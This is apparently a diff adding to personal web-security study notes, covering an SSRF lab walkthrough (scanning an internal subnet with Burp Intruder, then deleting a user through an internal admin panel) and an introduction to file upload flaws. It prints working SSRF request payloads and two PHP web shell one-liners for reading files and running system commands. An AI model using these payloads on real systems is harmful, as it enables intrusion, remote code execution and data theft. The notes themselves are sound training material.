@@ -1017,3 +1017,108 @@ stockApi=http://localhost/admin/delete?username=carlos
 Here, `/admin/delete` is the endpoint path and `username=carlos` is the query parameter specifying which user to delete. Sending this request causes the server to issue the delete request to itself over loopback, returning `HTTP/2 302 Found` (`Location: /admin`), deleting `carlos`, and solving the lab.
 
 ![](../../../assets/Pasted%20image%2020261201113449.png)
+
+
+# SSRF Attacks Against Other Back-End Systems
+
+SSRF isn't limited to targeting the server itself (`localhost` / `127.0.0.1`). Many web applications also communicate with other internal back-end services on private IP addresses (like `192.168.x.x` or `10.x.x.x`) that aren't directly reachable from the internet.
+
+Because these internal services rely on the network boundary to keep outsiders out, they often have weaker security. In many cases, they expose admin panels or sensitive features without requiring authentication, assuming anyone who can reach them is already on the trusted internal network.
+
+## Example
+
+Using the same stock-check example from earlier, suppose an internal admin panel is running on another machine at `http://192.168.0.68/admin`. An external user can't browse to that IP directly, but by changing the `stockApi` parameter, they can make the web server fetch it for them:
+
+```http
+POST /product/stock HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+stockApi=http://192.168.0.68/admin
+```
+
+The vulnerable server sends the request across the internal network to `192.168.0.68/admin` and returns the admin interface in its response.
+
+
+## Lab 9: Basic SSRF against another back-end system
+
+The goal of this lab is the same as before: remove the user `carlos` through the admin interface. This time, instead of running on `localhost`, the admin panel lives on an internal server somewhere in the `192.168.0.x` subnet on port `8080`, so we first need to find its IP address.
+
+### 1. Testing the Stock Check Endpoint in Repeater
+
+Just like in the previous lab, clicking **Check stock** sends a `POST /product/stock` request with a `stockApi` URL parameter. Sending that request to **Repeater** (`Ctrl+R`) and changing `stockApi` to `http://192.168.0.1:8080/admin` returns `HTTP/2 400 Bad Request` (`"Missing parameter"`). Testing every address from `.1` to `.255` manually in Repeater would take too long, so we can automate it with Burp Intruder.
+
+![](../../../assets/Pasted%20image%2020261201123348.png)
+
+### 2. Finding the Internal IP with Burp Intruder
+
+Send the request to **Intruder** (`Ctrl+I`) using **Sniper** mode. Click **Clear §** to remove the default markers, then highlight only the last octet of the IP and click **Add §** so it reads:
+
+```http
+stockApi=http://192.168.0.§1§:8080/admin
+```
+
+In the **Payloads** tab, set **Payload type** to **Numbers**, keep **Sequential**, set **From** `1` **To** `255` with **Step** `1`, and start the Intruder run.
+
+![](../../../assets/Pasted%20image%2020261201145032.png)
+
+### 3. Identifying the Admin Host
+
+Once the run finishes, sort the results by **Status code**. Almost every IP returns `400` or `500`, except entry `31`, which returns `200` (length `3376`). Checking that request confirms the admin interface is hosted at `http://192.168.0.31:8080/admin`. Send this request back to **Repeater**.
+
+![](../../../assets/Pasted%20image%2020261201145110.png)
+
+### 4. Removing `carlos` via Repeater
+
+In **Repeater**, update `stockApi` to include the delete endpoint `/admin/delete` and the `username=carlos` query parameter:
+
+```http
+stockApi=http://192.168.0.31:8080/admin/delete?username=carlos
+```
+
+Sending the request returns `HTTP/2 302 Found` with `Location: http://192.168.0.31:8080/admin`.
+
+![](../../../assets/Pasted%20image%2020261201145206.png)
+
+Refreshing the lab page confirms `carlos` has been removed and the lab is solved.
+
+![](../../../assets/Pasted%20image%2020261201150745.png)
+
+
+## What are file upload vulnerabilities?
+
+File upload vulnerabilities are when a web server allows users to upload files to its filesystem without sufficiently validating things like their name, type, contents, or size. Failing to properly enforce restrictions on these could mean that even a basic image upload function can be used to upload arbitrary and potentially dangerous files instead. This could even include server-side script files that enable remote code execution.
+
+In some cases, the act of uploading the file is in itself enough to cause damage. Other attacks may involve a follow-up HTTP request for the file, typically to trigger its execution by the server.
+
+## How do file upload vulnerabilities arise?
+
+Given the fairly obvious dangers, it's rare for websites in the wild to have no restrictions whatsoever on which files users are allowed to upload. More commonly, developers implement what they believe to be robust validation that is either inherently flawed or can be easily bypassed.
+
+For example, they may attempt to blacklist dangerous file types, but fail to account for parsing discrepancies when checking the file extensions. As with any blacklist, it's also easy to accidentally omit more obscure file types that may still be dangerous.
+
+In other cases, the website may attempt to check the file type by verifying properties that can be easily manipulated by an attacker using tools like Burp Proxy or Repeater.
+
+Ultimately, even robust validation measures may be applied inconsistently across the network of hosts and directories that form the website, resulting in discrepancies that can be exploited.
+
+## Exploiting unrestricted file uploads to deploy a web shell
+
+From a security perspective, the worst possible scenario is when a website allows you to upload server-side scripts, such as PHP, Java, or Python files, and is also configured to execute them as code. This makes it trivial to create your own web shell on the server.
+
+#### Web shell
+
+A web shell is a malicious script that enables an attacker to execute arbitrary commands on a remote web server simply by sending HTTP requests to the right endpoint.
+
+If you're able to successfully upload a web shell, you effectively have full control over the server. This means you can read and write arbitrary files, exfiltrate sensitive data, even use the server to pivot attacks against both internal infrastructure and other servers outside the network. For example, the following PHP one-liner could be used to read arbitrary files from the server's filesystem:
+
+`<?php echo file_get_contents('/path/to/target/file'); ?>`
+
+Once uploaded, sending a request for this malicious file will return the target file's contents in the response.
+
+A more versatile web shell may look something like this:
+
+`<?php echo system($_GET['command']); ?>`
+
+This script enables you to pass an arbitrary system command via a query parameter as follows:
+
+`GET /example/exploit.php?command=id HTTP/1.1`
+
